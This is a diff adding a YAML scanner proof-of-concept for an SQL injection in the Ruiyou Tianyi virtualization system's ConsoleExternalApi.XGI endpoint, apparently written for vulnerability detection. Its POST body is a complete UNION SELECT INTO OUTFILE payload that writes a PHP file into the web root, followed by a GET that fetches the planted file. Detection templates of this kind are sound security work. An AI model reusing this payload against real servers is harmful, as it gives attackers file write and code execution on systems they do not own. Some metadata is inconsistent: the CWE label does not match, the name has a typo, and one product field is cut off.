@@ -1,0 +1,96 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-2361
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: POST
+    Url: /ConsoleExternalApi.XGI?initParams=command_createUser__pwd_1&key=inner&sign=9252fae35ff226ec26c4d1d9566ebbde
+    Headers: |-
+      Content-Type: application/json
+      Cookie: PHPSESSID=t50ep2hj6cj7cvoitlrp7noop7; CookieLanguageName=ZH-CN; think_language=zh-CN; UserAuthtype=0
+    PostData: |-
+      {
+      "account": "1' union select '<?php echo(md5(\"dBa9d\"));unlink(__FILE__);?>',NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL into outfile '..\\\\..\\\\WebRoot\\\\Tss1234.xgi'#",
+      "userPwd": "1"
+      }
+    AdditionalParams: ""
+    Remark: 第1步：来源 POC 原始请求（匹配语义原样保留）
+    ExecuteCondition: ""
+  - Method: GET
+    Url: /Tss1234.xgi
+    Headers: ""
+    PostData: ""
+    AdditionalParams: ""
+    Remark: 第2步：来源 POC 原始请求（匹配语义原样保留）
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: status
+    ResponseIndex: 1
+    Target: status
+    Condition: equals
+    Content: "200"
+    Logic: ""
+    SpecialRules: []
+  - MatchType: text
+    ResponseIndex: 1
+    Target: body
+    Condition: contains
+    Content: 24ac7a1d67b5ee9e7334d3d5e146b41c
+    Logic: and
+    SpecialRules: []
+  - MatchType: text
+    ResponseIndex: 1
+    Target: header
+    Condition: contains
+    Content: text/html
+    Logic: and
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 80
+Author: TestSecScan
+CweId: CWE-200
+CvssScore: "7.5"
+Fingerprint: ""
+Lang:
+  - php
+Tags:
+  - sqli
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 瑞友天翼虚拟化系统consoleexternalapiQql注入漏洞
+    Description: |-
+      瑞友天翼 虚拟化系统 consoleexternalapi存在sql注入漏洞。
+      判定依据：状态码 200；响应体包含 24ac7a1d67b5ee9e7334d3d5e146b41c；响应头包含 text/html（沿用来源 POC 的匹配语义）。
+      特征随目标版本/部署变化时可能漏报；命中后建议人工复核确认。
+    Solution: 升级到官方修复版本；对相关接口增加鉴权与参数校验；命中后按漏洞类型处置。
+    AffectedProducts: ruiyoutianyi-xunihua-consoleexternalapi-sqli
+  en:
+    Name: ruiyoutianyi-xunihua-consoleexternalapi-sqli
+    Description: |-
+      Judged with the source POC match semantics: status == 200 and response contains "24ac7a1d67b5ee9e7334d3d5e146b41c" and response contains "text/html".
+      Misses when the response signature changes by version; review after a hit.
+    Solution: Upgrade to the official fixed version; add authentication and parameter validation; remediate by vulnerability type after a hit.
+    AffectedProducts: ruiyoutianyi-xunihua-con
+PocType: yaml
+AddTime: 2026-10-02T00:00:00+08:00
+References: https://www.cnvd.org.cn/
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 2
+SearchText: ""
+Hash: ""
+Vip: 0
